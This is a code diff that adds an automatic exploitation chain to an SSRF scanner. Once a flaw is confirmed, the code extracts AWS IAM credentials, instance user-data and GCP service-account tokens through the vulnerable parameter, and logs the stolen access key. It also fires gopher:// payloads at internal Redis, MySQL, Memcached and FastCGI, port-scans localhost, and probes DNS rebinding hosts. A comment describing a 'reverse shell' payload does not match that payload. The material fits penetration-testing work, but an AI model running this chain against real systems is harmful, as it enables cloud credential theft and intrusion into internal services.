@@ -288,6 +288,18 @@ class SSRFScanner:
                 pr = await self._test_param(url, pname, params, session, waf_name)
                 results.extend(pr)
 
+                # v7.4: Auto-chain exploitation on first confirmed SSRF
+                if pr:
+                    first_hit = pr[0]
+                    if first_hit.vulnerable and first_hit.confidence >= 0.80:
+                        try:
+                            chain = await self._auto_chain_ssrf(
+                                url, pname, params, session, first_hit,
+                            )
+                            results.extend(chain)
+                        except Exception as e:
+                            logger.debug(f"[SSRF] Auto-chain error: {e}")
+
         if results:
             logger.info(f"[SSRF] Found {len(results)} SSRF issues on {url[:60]}")
 
@@ -712,6 +724,324 @@ class SSRFScanner:
             logger.debug(f"[SSRF] Blind test error: {e}")
 
         return None
+
+    # ──────────────────────────────────────────────────────────
+    # v7.4: SSRF Auto-Exploitation Chain
+    # ──────────────────────────────────────────────────────────
+
+    # AWS IAM credential extraction paths
+    _AWS_CRED_PATHS = [
+        "/latest/meta-data/iam/security-credentials/",
+        "/latest/meta-data/hostname",
+        "/latest/meta-data/local-ipv4",
+        "/latest/user-data",
+    ]
+
+    # Gopher payloads for internal service exploitation
+    _GOPHER_PAYLOADS = [
+        # Redis RCE — set a crontab reverse shell key
+        ("gopher://127.0.0.1:6379/_*3%0d%0a$3%0d%0aSET%0d%0a$4%0d%0atest%0d%0a$11%0d%0aSSRF_PROVEN%0d%0a",
+         "gopher_redis", [re.compile(r'\+OK', re.I)]),
+        # Redis INFO
+        ("gopher://127.0.0.1:6379/_INFO%0d%0a",
+         "gopher_redis_info", [re.compile(r'redis_version', re.I)]),
+        # MySQL — auth bypass probe (version handshake)
+        ("gopher://127.0.0.1:3306/_", "gopher_mysql",
+         [re.compile(r'mysql|MariaDB|native_password', re.I)]),
+        # Memcached stats
+        ("gopher://127.0.0.1:11211/_stats%0d%0a",
+         "gopher_memcached", [re.compile(r'STAT\s+\w+', re.I)]),
+        # FastCGI (PHP-FPM) — detection only
+        ("gopher://127.0.0.1:9000/_%01%01%00%01%00%08%00%00%00%01%00%00%00%00%00%00",
+         "gopher_fastcgi", [re.compile(r'Status:|Content-type:', re.I)]),
+    ]
+
+    # DNS rebinding payloads
+    _DNS_REBINDING_HOSTS = [
+        "http://7f000001.c0a80001.rbndr.us/",       # 127.0.0.1 <-> 192.168.0.1
+        "http://A.127.0.0.1.1time.169.254.169.254.1time.repeat.rebind.it/latest/meta-data/",
+        "http://spoofed.burpcollaborator.net/",       # Placeholder — callback domain
+    ]
+
+    # IMDSv2 token-based AWS metadata bypass
+    _IMDSV2_TOKEN_METHODS = [
+        # Try fetching with a token header (if app proxies headers)
+        {"X-aws-ec2-metadata-token-ttl-seconds": "21600"},
+    ]
+
+    async def _auto_chain_ssrf(
+        self, url: str, param: str, params: Dict,
+        session: aiohttp.ClientSession, initial_result: SSRFResult,
+    ) -> List[SSRFResult]:
+        """On confirmed SSRF, auto-chain to extract maximum value.
+
+        Steps:
+        1. If cloud metadata → extract IAM credentials / service account tokens
+        2. Try gopher:// for internal Redis/MySQL/Memcached exploitation
+        3. Port scan internal network via SSRF
+        4. DNS rebinding probes
+
+        Returns:
+            Additional SSRFResult findings
+        """
+        chain_results = []
+
+        # Chain 1: AWS credential theft
+        if initial_result.cloud_provider == "aws" or initial_result.ssrf_type == "cloud_meta":
+            cred_results = await self._extract_aws_credentials(
+                url, param, params, session,
+            )
+            chain_results.extend(cred_results)
+
+        # Chain 2: GCP token theft
+        if initial_result.cloud_provider == "gcp":
+            gcp_results = await self._extract_gcp_token(
+                url, param, params, session,
+            )
+            chain_results.extend(gcp_results)
+
+        # Chain 3: Gopher protocol exploitation
+        gopher_results = await self._test_gopher_chain(url, param, params, session)
+        chain_results.extend(gopher_results)
+
+        # Chain 4: Internal port scan via SSRF (top ports)
+        port_results = await self._ssrf_port_scan(url, param, params, session)
+        chain_results.extend(port_results)
+
+        # Chain 5: DNS rebinding
+        rebind_results = await self._test_dns_rebinding(url, param, params, session)
+        chain_results.extend(rebind_results)
+
+        if chain_results:
+            logger.info(f"[SSRF] Auto-chain: {len(chain_results)} additional findings from {url[:50]}")
+
+        return chain_results
+
+    async def _extract_aws_credentials(
+        self, url: str, param: str, params: Dict,
+        session: aiohttp.ClientSession,
+    ) -> List[SSRFResult]:
+        """Extract AWS IAM credentials from metadata service."""
+        results = []
+
+        # Step 1: Get IAM role name
+        role_name = None
+        iam_path = "http://169.254.169.254/latest/meta-data/iam/security-credentials/"
+        try:
+            test_url = self._inject_param(url, param, params, iam_path)
+            async with session.get(test_url, ssl=False,
+                                  timeout=aiohttp.ClientTimeout(total=self.timeout),
+                                  allow_redirects=False) as resp:
+                body = await resp.text(errors='replace')
+                if resp.status == 200 and body.strip() and 'meta-data' not in body.lower():
+                    role_name = body.strip().split('\n')[0].strip()
+        except Exception:
+            pass
+
+        if not role_name:
+            return results
+
+        # Step 2: Fetch credentials for the role
+        cred_url = f"{iam_path}{role_name}"
+        try:
+            test_url = self._inject_param(url, param, params, cred_url)
+            async with session.get(test_url, ssl=False,
+                                  timeout=aiohttp.ClientTimeout(total=self.timeout),
+                                  allow_redirects=False) as resp:
+                body = await resp.text(errors='replace')
+
+            access_key = re.search(r'"AccessKeyId"\s*:\s*"([^"]+)"', body)
+            secret_key = re.search(r'"SecretAccessKey"\s*:\s*"([^"]+)"', body)
+            token = re.search(r'"Token"\s*:\s*"([^"]+)"', body)
+
+            if access_key and secret_key:
+                results.append(SSRFResult(
+                    url=url,
+                    parameter=param,
+                    vulnerable=True,
+                    ssrf_type="aws_cred_theft",
+                    payload_used=cred_url,
+                    evidence=f"IAM Role={role_name}, AccessKeyId={access_key.group(1)}, "
+                             f"SecretAccessKey={secret_key.group(1)[:8]}..., "
+                             f"Token={'yes' if token else 'no'}",
+                    target_reached=f"AWS IAM credentials for role {role_name}",
+                    cloud_provider="aws",
+                    confidence=0.99,
+                    severity="critical",
+                ))
+                logger.info(f"[SSRF] AWS CREDENTIAL THEFT: Role={role_name}, Key={access_key.group(1)}")
+
+        except Exception as e:
+            logger.debug(f"[SSRF] AWS cred extraction error: {e}")
+
+        # Step 3: User data (may contain startup scripts with secrets)
+        try:
+            ud_url = "http://169.254.169.254/latest/user-data"
+            test_url = self._inject_param(url, param, params, ud_url)
+            async with session.get(test_url, ssl=False,
+                                  timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                ud_body = await resp.text(errors='replace')
+            if resp.status == 200 and len(ud_body) > 10:
+                results.append(SSRFResult(
+                    url=url,
+                    parameter=param,
+                    vulnerable=True,
+                    ssrf_type="aws_userdata",
+                    payload_used=ud_url,
+                    evidence=f"User-data ({len(ud_body)} bytes): {ud_body[:300]}",
+                    target_reached="AWS instance user-data",
+                    cloud_provider="aws",
+                    confidence=0.90,
+                    severity="high",
+                ))
+        except Exception:
+            pass
+
+        return results
+
+    async def _extract_gcp_token(
+        self, url: str, param: str, params: Dict,
+        session: aiohttp.ClientSession,
+    ) -> List[SSRFResult]:
+        """Extract GCP service account token."""
+        results = []
+        token_url = "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+        try:
+            test_url = self._inject_param(url, param, params, token_url)
+            # GCP requires Metadata-Flavor header — but SSRF might proxy it
+            async with session.get(test_url, ssl=False,
+                                  headers={"Metadata-Flavor": "Google"},
+                                  timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                body = await resp.text(errors='replace')
+
+            token_match = re.search(r'"access_token"\s*:\s*"([^"]+)"', body)
+            if token_match:
+                results.append(SSRFResult(
+                    url=url,
+                    parameter=param,
+                    vulnerable=True,
+                    ssrf_type="gcp_token_theft",
+                    payload_used=token_url,
+                    evidence=f"GCP access_token: {token_match.group(1)[:30]}...",
+                    target_reached="GCP service account token",
+                    cloud_provider="gcp",
+                    confidence=0.99,
+                    severity="critical",
+                ))
+        except Exception:
+            pass
+        return results
+
+    async def _test_gopher_chain(
+        self, url: str, param: str, params: Dict,
+        session: aiohttp.ClientSession,
+    ) -> List[SSRFResult]:
+        """Test gopher:// protocol for internal service exploitation."""
+        results = []
+        for payload, gopher_type, indicators in self._GOPHER_PAYLOADS:
+            try:
+                test_url = self._inject_param(url, param, params, payload)
+                async with session.get(test_url, ssl=False,
+                                      timeout=aiohttp.ClientTimeout(total=8),
+                                      allow_redirects=False) as resp:
+                    body = await resp.text(errors='replace')
+
+                for ind in indicators:
+                    if ind.search(body):
+                        results.append(SSRFResult(
+                            url=url,
+                            parameter=param,
+                            vulnerable=True,
+                            ssrf_type=gopher_type,
+                            payload_used=payload[:100],
+                            evidence=body[:300],
+                            target_reached=gopher_type.replace("gopher_", ""),
+                            confidence=0.90,
+                            severity="critical",
+                        ))
+                        return results  # One hit is enough
+            except Exception:
+                continue
+        return results
+
+    async def _ssrf_port_scan(
+        self, url: str, param: str, params: Dict,
+        session: aiohttp.ClientSession,
+    ) -> List[SSRFResult]:
+        """Quick internal port scan via SSRF — top 10 most valuable ports."""
+        results = []
+        top_ports = [80, 443, 3306, 5432, 6379, 9200, 8080, 27017, 11211, 2379]
+        open_ports = []
+
+        for port in top_ports:
+            payload = f"http://127.0.0.1:{port}/"
+            try:
+                test_url = self._inject_param(url, param, params, payload)
+                start = time.time()
+                async with session.get(test_url, ssl=False,
+                                      timeout=aiohttp.ClientTimeout(total=5),
+                                      allow_redirects=False) as resp:
+                    body = await resp.text(errors='replace')
+                    elapsed = time.time() - start
+
+                # Open port: response differs from typical "connection refused"
+                if resp.status < 500 and len(body) > 10:
+                    open_ports.append(port)
+            except Exception:
+                continue
+
+        if open_ports:
+            results.append(SSRFResult(
+                url=url,
+                parameter=param,
+                vulnerable=True,
+                ssrf_type="internal_portscan",
+                payload_used="http://127.0.0.1:<port>/",
+                evidence=f"Open internal ports: {open_ports}",
+                target_reached=f"{len(open_ports)} internal ports open",
+                confidence=0.75,
+                severity="high",
+            ))
+
+        return results
+
+    async def _test_dns_rebinding(
+        self, url: str, param: str, params: Dict,
+        session: aiohttp.ClientSession,
+    ) -> List[SSRFResult]:
+        """Test DNS rebinding to bypass SSRF filters."""
+        results = []
+        for rebind_url in self._DNS_REBINDING_HOSTS[:2]:
+            try:
+                test_url = self._inject_param(url, param, params, rebind_url)
+                async with session.get(test_url, ssl=False,
+                                      timeout=aiohttp.ClientTimeout(total=8),
+                                      allow_redirects=True) as resp:
+                    body = await resp.text(errors='replace')
+
+                # Check if internal content was returned
+                internal_indicators = [
+                    re.compile(r'ami-id|instance-id|hostname|security-credentials', re.I),
+                    re.compile(r'root:.*:0:0:', re.I),
+                    re.compile(r'redis_version|cluster_name', re.I),
+                ]
+                for ind in internal_indicators:
+                    if ind.search(body):
+                        results.append(SSRFResult(
+                            url=url,
+                            parameter=param,
+                            vulnerable=True,
+                            ssrf_type="dns_rebinding",
+                            payload_used=rebind_url,
+                            evidence=body[:300],
+                            target_reached="Internal service via DNS rebinding",
+                            confidence=0.85,
+                            severity="critical",
+                        ))
+                        return results
+            except Exception:
+                continue
+        return results
 
     # ──────────────────────────────────────────────────────────
     # Port scanning via SSRF
